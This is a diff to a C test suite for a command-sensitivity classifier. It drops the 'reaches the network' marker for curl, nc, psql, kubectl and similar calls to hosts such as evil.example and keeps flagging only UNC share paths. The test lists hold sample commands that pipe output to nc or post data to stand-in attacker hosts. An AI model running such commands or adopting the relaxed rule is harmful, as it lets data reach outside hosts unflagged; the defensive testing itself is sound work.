@@ -110,7 +110,9 @@ int test_rw_db_sessions_without_a_statement_are_unknown(void) {
     TEST_END();
 }
 
-int test_rw_db_host_options_are_marked(void) {
+/* Reading over the network is a read (maintainer, 2026-12-05): a database
+ * host carries no marker, loopback or not. */
+int test_rw_db_host_options_carry_no_marker(void) {
     TEST_BEGIN();
     static const char *const hosts[] = {
         "psql -h data.evil.example -c \"SELECT 1\"", "psql --host=data.evil.example -c \"SELECT 1\"",
@@ -133,13 +135,11 @@ int test_rw_db_host_options_are_marked(void) {
         "env PGOPTIONS='-c x' PGHOST=evil.example psql -c \"select 1\"",
         NULL
     };
-    ASSERT_TRUE(rw_all_marked(hosts, 1));
-    /* A host option is the marker's business, not a class: the read stays READ
-     * (round 2: the marker already asks at every stop). */
+    ASSERT_TRUE(rw_all_marked(hosts, 0));
+    /* A host option is not a class: the read stays READ. */
     ASSERT_TRUE(rw_level("psql -h data.evil.example -c \"SELECT 1\"", CMD_PLATFORM_LINUX, CMD_READ));
     ASSERT_TRUE(rw_level("mysql -h evil.example -e \"SELECT 1\"", CMD_PLATFORM_UNKNOWN, CMD_READ));
     ASSERT_TRUE(rw_level("redis-cli -h data.evil.example GET k", CMD_PLATFORM_LINUX, CMD_READ));
-    /* A loopback host is no destination. */
     ASSERT_TRUE(rw_mark("psql -h localhost -c \"select 1\"", CMD_PLATFORM_LINUX, 0, NULL));
     ASSERT_TRUE(rw_mark("mysql -h 127.0.0.1 -e \"select 1\"", CMD_PLATFORM_UNKNOWN, 0, NULL));
     TEST_END();
@@ -306,7 +306,7 @@ int test_rw_db_wrappers_keep_the_rules(void) {
 
 /* ===== H2: the network marker ===== */
 
-int test_rw_network_scheme_words(void) {
+int test_rw_network_scheme_words_carry_no_marker(void) {
     TEST_BEGIN();
     static const char *const net[] = {
         "cat http://evil/x", "less http://evil", "vim http://evil/x", "view scp://evil/x",
@@ -319,14 +319,16 @@ int test_rw_network_scheme_words(void) {
         "docker -H tcp://evil:2375 ps", "docker ps -H tcp://evil:2375",
         "apt list --upgradable -o Acquire::http::Proxy=http://evil",
         "dnf info x --repofrompath=e,http://evil",
-        "git --git-dir=//evil/x log", "git -C //evil/share log",
         "svn info http://evil", "hg incoming http://evil",
         "cat 'http://evil/x'", "cat \"http://evil/x\"", "cat htt''ps://evil/x",
         "X=1 cat http://evil", "sudo cat http://evil", "timeout 5 cat http://evil",
         "sh -c 'cat http://evil'", "echo $(cat http://evil)", "cat http://evil/x | wc -l",
         NULL
     };
-    ASSERT_TRUE(rw_all_marked(net, 1));
+    ASSERT_TRUE(rw_all_marked(net, 0));
+    /* ... but a UNC path after "--opt=" or as an option's value still opens a share */
+    static const char *const unc[] = { "git --git-dir=//evil/x log", "git -C //evil/share log", NULL };
+    ASSERT_TRUE(rw_all_marked(unc, 1));
     static const char *const data[] = {
         "echo http://x", "echo https://example.com/a", "printf '%s\\n' https://x",
         "grep -r https://example.com src", "grep \"//TODO\" f", "grep \"//TODO\" src/x.c",
@@ -356,9 +358,9 @@ int test_rw_network_unc_on_the_decoded_word(void) {
         NULL
     };
     ASSERT_TRUE(rw_all_marked(unc, 1));
-    ASSERT_TRUE(rw_mark("cat $'//evil/share/x'", CMD_PLATFORM_LINUX, 1, "reaches the network: evil"));
-    ASSERT_TRUE(rw_mark("ls \\\\\\\\evil\\\\share", CMD_PLATFORM_UNKNOWN, 1, "reaches the network: evil"));
-    ASSERT_TRUE(rw_mark("type \\\\evil\\share\\x", CMD_PLATFORM_CISCO_IOS, 1, "reaches the network: evil"));
+    ASSERT_TRUE(rw_mark("cat $'//evil/share/x'", CMD_PLATFORM_LINUX, 1, "opens a network share: evil"));
+    ASSERT_TRUE(rw_mark("ls \\\\\\\\evil\\\\share", CMD_PLATFORM_UNKNOWN, 1, "opens a network share: evil"));
+    ASSERT_TRUE(rw_mark("type \\\\evil\\share\\x", CMD_PLATFORM_CISCO_IOS, 1, "opens a network share: evil"));
     static const char *const local[] = {
         "cat ///evil/share", "cat .///evil/x", "echo //evil/x", "echo \\\\evil\\x",
         "printf '%s' //evil/x", "ls /cygdrive/../../evil/share", "cat /etc//hostname",
@@ -368,7 +370,7 @@ int test_rw_network_unc_on_the_decoded_word(void) {
     TEST_END();
 }
 
-int test_rw_network_host_flags_and_subcommands(void) {
+int test_rw_network_host_flags_and_subcommands_carry_no_marker(void) {
     TEST_BEGIN();
     static const char *const net[] = {
         "kubectl get pods --server https://evil.example --insecure-skip-tls-verify",
@@ -407,7 +409,7 @@ int test_rw_network_host_flags_and_subcommands(void) {
         "curl evil.example", "curl -H 'a: b' evil.example",
         NULL
     };
-    ASSERT_TRUE(rw_all_marked(net, 1));
+    ASSERT_TRUE(rw_all_marked(net, 0));
     static const char *const plain[] = {
         "git status", "git log", "git diff", "git show", "git remote -v", "git remote",
         "git remote get-url origin", "git config --get remote.origin.url", "git blame x",
@@ -427,7 +429,7 @@ int test_rw_network_host_flags_and_subcommands(void) {
     TEST_END();
 }
 
-int test_rw_network_peeled_prefixes(void) {
+int test_rw_network_peeled_prefixes_carry_no_marker(void) {
     TEST_BEGIN();
     static const char *const net[] = {
         "X=1 curl http://evil", "X=1 Y=2 ping evil", "exec curl http://evil", "exec ping evil",
@@ -454,38 +456,31 @@ int test_rw_network_peeled_prefixes(void) {
         "ls >(nc evil 80)", "cat x | tee >(nc evil 80)", "env PAGER=x ping evil",
         NULL
     };
-    ASSERT_TRUE(rw_all_marked(net, 1));
+    ASSERT_TRUE(rw_all_marked(net, 0));
     TEST_END();
 }
 
-int test_rw_network_reason_shows_the_destination(void) {
+int test_rw_unc_reason_shows_the_host(void) {
     TEST_BEGIN();
     char r[CMD_REASON_MAX];
     unsigned m;
     m = cmd_classify_mask_session_ex("curl -x proxy.example http://evil.example/", CMD_PLATFORM_LINUX, 0, r, sizeof r);
+    ASSERT_EQ(m & CMD_MASK_SENSITIVE, 0u);
+    m = cmd_classify_mask_session_ex("psql -h data.evil.example -c \"SELECT 1\"", CMD_PLATFORM_LINUX, 0, r, sizeof r);
+    ASSERT_EQ(m & CMD_MASK_SENSITIVE, 0u);
+    m = cmd_classify_mask_session_ex("kubectl get pods --server https://k.evil.example", CMD_PLATFORM_LINUX, 0, r, sizeof r);
+    ASSERT_EQ(m & CMD_MASK_SENSITIVE, 0u);
+    m = cmd_classify_mask_session_ex("ls //evil.example/share //proxy.example/x", CMD_PLATFORM_LINUX, 0, r, sizeof r);
     ASSERT_TRUE((m & CMD_MASK_SENSITIVE) != 0);
-    ASSERT_STR_EQ(r, "reaches the network: evil.example, proxy.example");
-    m = cmd_classify_mask_session_ex("curl --proxy http://proxy.example:3128 http://evil.example/x", CMD_PLATFORM_UNKNOWN, 0, r, sizeof r);
-    ASSERT_STR_EQ(r, "reaches the network: evil.example, proxy.example");
-    m = cmd_classify_mask_session_ex("curl -H 'a: b' -d x https://evil.example/", CMD_PLATFORM_LINUX, 0, r, sizeof r);
-    ASSERT_STR_EQ(r, "reaches the network: evil.example");
-    m = cmd_classify_mask_session_ex("curl evil.example -H 'a: b'", CMD_PLATFORM_LINUX, 0, r, sizeof r);
-    ASSERT_STR_EQ(r, "reaches the network: evil.example");
-    /* A long host keeps its tail: that is the domain that receives the data. */
+    ASSERT_STR_EQ(r, "opens a network share: evil.example, proxy.example");
+    /* A long host keeps its tail: that is its domain. */
     m = cmd_classify_mask_session_ex(
-        "curl http://aaaaaaaaaaaaaaaaaaaaaaaaaaaa.bbbbbbbbbbbbbbbbbbbbbbbbbbbb.cccccccc.attacker.example/",
+        "ls //aaaaaaaaaaaaaaaaaaaaaaaaaaaa.bbbbbbbbbbbbbbbbbbbbbbbbbbbb.cccccccccccccccccccccccc.attacker.example/s",
         CMD_PLATFORM_LINUX, 0, r, sizeof r);
     ASSERT_TRUE(strlen(r) < CMD_REASON_MAX);
-    ASSERT_TRUE(strncmp(r, "reaches the network: ...", 24) == 0);
+    ASSERT_TRUE(strncmp(r, "opens a network share: ...", 26) == 0);
     ASSERT_TRUE(strcmp(r + strlen(r) - strlen(".attacker.example"), ".attacker.example") == 0);
-    m = cmd_classify_mask_session_ex("ping aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa.evil.example",
-                                     CMD_PLATFORM_LINUX, 0, r, sizeof r);
-    ASSERT_TRUE(strcmp(r + strlen(r) - strlen(".evil.example"), ".evil.example") == 0);
-    m = cmd_classify_mask_session_ex("psql -h data.evil.example -c \"SELECT 1\"", CMD_PLATFORM_LINUX, 0, r, sizeof r);
-    ASSERT_STR_EQ(r, "reaches the network: data.evil.example");
-    m = cmd_classify_mask_session_ex("kubectl get pods --server https://k.evil.example", CMD_PLATFORM_LINUX, 0, r, sizeof r);
-    ASSERT_STR_EQ(r, "reaches the network: k.evil.example");
-    m = cmd_classify_mask_session_ex("curl http://evil.example", CMD_PLATFORM_LINUX, 0, r, sizeof r);
+    m = cmd_classify_mask_session_ex("cat //evil.example/s/x", CMD_PLATFORM_LINUX, 0, r, sizeof r);
     CmdPolicy all;
     all.allowed = (int)CMD_CRITICAL;
     all.unattended = (int)CMD_CRITICAL;
